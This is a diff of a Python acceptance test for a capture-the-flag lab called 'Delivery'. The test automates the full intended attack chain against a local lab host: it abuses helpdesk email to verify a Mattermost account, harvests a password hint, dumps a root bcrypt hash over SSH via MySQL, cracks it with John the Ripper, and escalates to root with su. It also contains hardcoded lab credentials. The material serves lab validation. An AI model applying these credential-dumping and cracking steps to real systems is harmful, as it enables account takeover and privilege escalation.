@@ -1,24 +1,25 @@
 #!/usr/bin/env python3
-"""Network-only end-to-end acceptance for the Delivery target.
+"""Player-side acceptance for Delivery's real business and attack paths.
 
-The test never uses docker exec, bind mounts, container filesystems, or the
-release manifest to read a target-side Flag. The manifest is used only as the
-expected answer set.
+Only public HTTP, SMTP-triggered application behavior, and SSH are used to
+obtain Flags. The CI manifest is an expected-answer source only.
 """
 from __future__ import annotations
 
 import json
 import os
 import re
+import subprocess
+import tempfile
 import time
 from pathlib import Path
 from urllib.parse import urlparse, parse_qs, urljoin
 
-import bcrypt
 import paramiko
 import requests
 from bs4 import BeautifulSoup
 
+LANDING = os.environ.get("DELIVERY_LANDING_URL", "http://delivery.trytopwn.test")
 HELPDESK = os.environ.get("DELIVERY_HELPDESK_URL", "http://helpdesk.delivery.trytopwn.test")
 MATTERMOST = os.environ.get("DELIVERY_MATTERMOST_URL", "http://delivery.trytopwn.test:8065")
 SSH_PORT = int(os.environ.get("DELIVERY_SSH_PORT", "2222"))
@@ -26,8 +27,8 @@ TICKET_EMAIL = "delivery-e2e@example.net"
 MM_USER = "deliverye2e"
 MM_PASSWORD = "E2E-Player-Password-2026!"
 SSH_USER_PASSWORD = "Youve_G0t_Mail!"
-ROOT_PASSWORD = "PleaseSubscribe!21"
 MANIFEST = Path(os.environ.get("DELIVERY_RELEASE_MANIFEST", "labs/delivery/flags/releases/0.1.0.json"))
+STATE = Path(os.environ.get("DELIVERY_E2E_STATE", "/tmp/delivery-e2e-state.json"))
 
 
 def require(condition, message):
@@ -57,6 +58,20 @@ def parse_hidden(form):
     return data
 
 
+def check_public_business():
+    landing = wait_for(LANDING + "/")
+    soup = BeautifulSoup(landing.text, "html.parser")
+    require(soup.select_one("h1") is not None, "public landing page heading missing")
+    links = [urljoin(LANDING + "/", item.get("href", "")) for item in soup.select("a[href]")]
+    require(any("helpdesk.delivery.trytopwn.test" in item for item in links), "landing page HelpDesk navigation missing")
+    require(any("delivery.trytopwn.test:8065" in item for item in links), "landing page workspace navigation missing")
+
+    workspace = wait_for(MATTERMOST + "/")
+    require("mattermost" in workspace.text.lower(), "Mattermost browser application shell missing")
+    wait_for(HELPDESK + "/")
+    wait_for(MATTERMOST + "/api/v4/system/ping")
+
+
 def create_ticket():
     session = requests.Session()
     deadline = time.time() + 180
@@ -73,6 +88,13 @@ def create_ticket():
     soup = BeautifulSoup(response.text, "html.parser")
     form = soup.select_one("form#ticketForm")
     require(form is not None, "osTicket guest ticket form missing")
+
+    stylesheets = [item.get("href") for item in soup.select('link[rel~="stylesheet"][href]')]
+    require(stylesheets, "osTicket page has no stylesheet references")
+    asset = session.get(urljoin(HELPDESK + "/", stylesheets[0]), timeout=15)
+    require(asset.ok and "text/css" in asset.headers.get("content-type", "").lower(),
+            "osTicket stylesheet is not delivered as a real CSS asset")
+
     data = parse_hidden(form)
     data.update({
         "a": "open",
@@ -99,9 +121,8 @@ def create_ticket():
         elif element.get("type") not in ("submit", "button", "reset", "file"):
             data[name] = element.get("value", "Delivery E2E")
 
-    # osTicket deliberately randomizes dynamic form input names per session.
-    # Bind required values through their visible labels instead of assuming
-    # static POST keys such as "email" or "message".
+    # osTicket randomizes dynamic form field names; bind required values by
+    # their visible labels rather than assuming static POST keys.
     for label in form.select("label"):
         label_text = label.get_text(" ", strip=True).lower()
         control = label.find(["input", "textarea", "select"])
@@ -139,13 +160,14 @@ def register_mattermost(alias):
         "last_name": "Learner",
     }
     response = requests.post(MATTERMOST + "/api/v4/users", json=payload, timeout=30)
-    require(response.status_code in (200, 201), "Mattermost registration failed: HTTP %s %s" % (response.status_code, response.text[:250]))
+    require(response.status_code in (200, 201),
+            "Mattermost registration failed: HTTP %s %s" % (response.status_code, response.text[:250]))
     user = response.json()
     require(user.get("email") == alias, "Mattermost did not register the generated ticket alias")
     return user["id"]
 
 
-def ticket_thread(session, ticket_number, timeout=90):
+def ticket_thread(session, ticket_number, timeout=120):
     response = session.get(HELPDESK + "/login.php", timeout=15)
     soup = BeautifulSoup(response.text, "html.parser")
     form = soup.select_one("form#clientLogin")
@@ -154,6 +176,7 @@ def ticket_thread(session, ticket_number, timeout=90):
     data.update({"lemail": TICKET_EMAIL, "lticket": ticket_number})
     response = session.post(HELPDESK + "/login.php", data=data, allow_redirects=True, timeout=20)
     require(response.ok, "osTicket ticket status login failed: HTTP %s" % response.status_code)
+
     deadline = time.time() + timeout
     while time.time() < deadline:
         page = session.get(HELPDESK + "/tickets.php", timeout=15)
@@ -168,6 +191,11 @@ def ticket_thread(session, ticket_number, timeout=90):
                         candidates.append(detail.text)
         for html in candidates:
             if "do_verify_email" in html:
+                visible = BeautifulSoup(html, "html.parser").get_text(" ", strip=True)
+                require("Delivery E2E support request" in visible,
+                        "original ticket subject is missing from the ticket thread")
+                require("Please confirm the delivery status" in visible,
+                        "original ticket message is missing from the ticket thread")
                 return html
         time.sleep(2)
     raise AssertionError("Mattermost verification email did not appear in the real osTicket ticket thread")
@@ -185,10 +213,17 @@ def verify_mattermost_email(thread_html):
     token = parse_qs(parsed.query).get("token", [None])[0]
     require(token, "verification URL contains no token")
     response = requests.post(MATTERMOST + "/api/v4/users/email/verify", json={"token": token}, timeout=20)
-    require(response.status_code in (200, 201), "Mattermost email verification failed: HTTP %s" % response.status_code)
+    require(response.status_code in (200, 201),
+            "Mattermost email verification failed: HTTP %s %s" % (response.status_code, response.text[:250]))
 
 
 def mattermost_channel_flag(user_id, expected_flag):
+    invalid = requests.post(MATTERMOST + "/api/v4/users/login", json={
+        "login_id": MM_USER,
+        "password": "incorrect-password-for-regression",
+    }, timeout=20)
+    require(invalid.status_code == 401, "Mattermost accepted an invalid password")
+
     response = requests.post(MATTERMOST + "/api/v4/users/login", json={
         "login_id": MM_USER,
         "password": MM_PASSWORD,
@@ -197,25 +232,45 @@ def mattermost_channel_flag(user_id, expected_flag):
     token = response.headers.get("Token")
     require(token, "Mattermost login returned no session token")
     headers = {"Authorization": "Bearer " + token}
+
     team_response = requests.get(MATTERMOST + "/api/v4/teams/name/delivery", headers=headers, timeout=20)
     require(team_response.ok, "Mattermost Delivery team unavailable")
     team = team_response.json()
     join = requests.post(MATTERMOST + "/api/v4/teams/%s/members" % team["id"], headers=headers,
                          json={"team_id": team["id"], "user_id": user_id}, timeout=20)
-    require(join.status_code in (200, 201, 400), "could not join public Delivery team")
-    channels_response = requests.get(MATTERMOST + "/api/v4/teams/%s/channels" % team["id"], headers=headers, timeout=20)
+    require(join.status_code in (200, 201),
+            "new Mattermost user could not join the public Delivery team: HTTP %s" % join.status_code)
+
+    channels_response = requests.get(MATTERMOST + "/api/v4/teams/%s/channels" % team["id"],
+                                     headers=headers, timeout=20)
     require(channels_response.ok, "Mattermost channels unavailable")
     channel = next((item for item in channels_response.json() if item.get("name") == "internal"), None)
     require(channel is not None, "Internal channel missing")
     join_channel = requests.post(MATTERMOST + "/api/v4/channels/%s/members" % channel["id"], headers=headers,
                                  json={"user_id": user_id}, timeout=20)
-    require(join_channel.status_code in (200, 201, 400), "could not join public Internal channel")
+    require(join_channel.status_code in (200, 201),
+            "new Mattermost user could not join the public Internal channel: HTTP %s" % join_channel.status_code)
+
     posts_response = requests.get(MATTERMOST + "/api/v4/channels/%s/posts?per_page=100" % channel["id"],
                                   headers=headers, timeout=20)
     require(posts_response.ok, "could not read Internal channel posts")
     messages = [post.get("message", "") for post in posts_response.json().get("posts", {}).values()]
-    require(any(expected_flag in message for message in messages), "Web Flag not found in the real Internal channel")
-    return token
+    require(any(expected_flag in message for message in messages),
+            "Web Flag not found in the real Internal channel")
+    hint_message = next((message for message in messages if "Password hygiene reminder:" in message), None)
+    require(hint_message is not None, "root password-pattern hint is missing from Internal channel")
+    hint = re.search(r"shared base phrase,\s*([^,\s]+),\s*followed by two digits", hint_message)
+    require(hint is not None, "root password-pattern hint is not usable")
+    base_phrase = hint.group(1)
+
+    logout = requests.post(MATTERMOST + "/api/v4/users/logout", headers=headers, timeout=20)
+    require(logout.status_code == 200, "Mattermost logout failed")
+    relogin = requests.post(MATTERMOST + "/api/v4/users/login", json={
+        "login_id": MM_USER,
+        "password": MM_PASSWORD,
+    }, timeout=20)
+    require(relogin.ok and relogin.headers.get("Token"), "Mattermost re-login failed after logout")
+    return base_phrase
 
 
 def ssh_command(client, command):
@@ -227,7 +282,34 @@ def ssh_command(client, command):
     return output
 
 
-def ssh_stages(expected_user_flag, expected_root_flag):
+def crack_root_password(root_hash, base_phrase):
+    require(shutil_which_john(), "John the Ripper is not installed in the CI runner")
+    with tempfile.TemporaryDirectory(prefix="delivery-john-") as directory:
+        root = Path(directory)
+        hash_file = root / "mattermost-root.hash"
+        wordlist = root / "passwords.txt"
+        pot = root / "john.pot"
+        hash_file.write_text("delivery-root:" + root_hash + "\n", encoding="utf-8")
+        wordlist.write_text("\n".join(base_phrase + ("%02d" % number) for number in range(100)) + "\n",
+                            encoding="utf-8")
+        subprocess.run(
+            ["john", "--format=bcrypt", "--wordlist=" + str(wordlist), "--pot=" + str(pot), str(hash_file)],
+            capture_output=True, text=True, timeout=120, check=False,
+        )
+        shown = subprocess.run(
+            ["john", "--show", "--format=bcrypt", "--pot=" + str(pot), str(hash_file)],
+            capture_output=True, text=True, timeout=30, check=False,
+        )
+        cracked_line = next((line for line in shown.stdout.splitlines()
+                             if line.startswith("delivery-root:")), None)
+        require(cracked_line is not None, "offline bcrypt cracking did not recover the Mattermost root password")
+        password = cracked_line.split(":", 2)[1]
+        require(re.fullmatch(re.escape(base_phrase) + r"\d{2}", password) is not None,
+                "recovered password does not match the disclosed password-pattern hint")
+        return password
+
+
+def ssh_stages(expected_user_flag, expected_root_flag, base_phrase):
     client = paramiko.SSHClient()
     client.set_missing_host_key_policy(paramiko.AutoAddPolicy())
     client.connect("127.0.0.1", port=SSH_PORT, username="maildeliverer",
@@ -245,16 +327,20 @@ def ssh_stages(expected_user_flag, expected_root_flag):
         query = "mysql -h127.0.0.1 -u%s -p'%s' mattermost -Nse \"SELECT Password FROM Users WHERE Username='root' LIMIT 1\"" % (db_user, db_password)
         root_hash = ssh_command(client, query)
         require(root_hash.startswith("$2"), "Mattermost root bcrypt hash not found")
-        require(bcrypt.checkpw(ROOT_PASSWORD.encode(), root_hash.encode()), "Mattermost root hash does not match the documented password")
+        root_password = crack_root_password(root_hash, base_phrase)
 
         channel = client.get_transport().open_session()
         channel.get_pty()
         channel.exec_command("su - root -c 'cat /root/root.txt'")
-        time.sleep(1)
-        if channel.recv_ready():
-            channel.recv(4096)
-        channel.send(ROOT_PASSWORD + "\n")
-        output = b""
+        prompt = b""
+        deadline = time.time() + 5
+        while time.time() < deadline and b"Password:" not in prompt:
+            if channel.recv_ready():
+                prompt += channel.recv(4096)
+            else:
+                time.sleep(0.1)
+        channel.send(root_password + "\n")
+        output = prompt
         deadline = time.time() + 15
         while time.time() < deadline:
             if channel.recv_ready():
@@ -265,7 +351,8 @@ def ssh_stages(expected_user_flag, expected_root_flag):
         if channel.recv_ready():
             output += channel.recv(4096)
         text = output.decode("utf-8", "replace")
-        require(expected_root_flag in text, "Root Flag not obtained through su")
+        require(expected_root_flag in text, "Root Flag not obtained through the real su authentication path")
+        return root_password
     finally:
         client.close()
 
@@ -274,15 +361,24 @@ def main():
     manifest = json.loads(MANIFEST.read_text(encoding="utf-8"))
     flags = manifest["flags"]
     require(set(flags) == {"web", "user", "root"}, "release manifest must contain web/user/root Flags")
-    wait_for(MATTERMOST + "/api/v4/system/ping")
-    wait_for(HELPDESK + "/")
+    check_public_business()
     session, ticket_number, alias = create_ticket()
     user_id = register_mattermost(alias)
     thread = ticket_thread(session, ticket_number)
     verify_mattermost_email(thread)
-    mattermost_channel_flag(user_id, flags["web"])
-    ssh_stages(flags["user"], flags["root"])
-    print("PASS: guest ticket -> genuine email verification -> Internal Web Flag -> SSH User Flag -> bcrypt/root Flag")
+    base_phrase = mattermost_channel_flag(user_id, flags["web"])
+    root_password = ssh_stages(flags["user"], flags["root"], base_phrase)
+    STATE.write_text(json.dumps({
+        "ticket_number": ticket_number,
+        "ticket_email": TICKET_EMAIL,
+        "mattermost_username": MM_USER,
+    }, indent=2) + "\n", encoding="utf-8")
+    print("PASS: ticket business flow -> real SMTP/osTicket verification -> Internal Web Flag -> SSH User Flag -> offline bcrypt cracking -> su Root Flag")
+
+
+def shutil_which_john():
+    import shutil
+    return shutil.which("john") is not None
 
 
 if __name__ == "__main__":
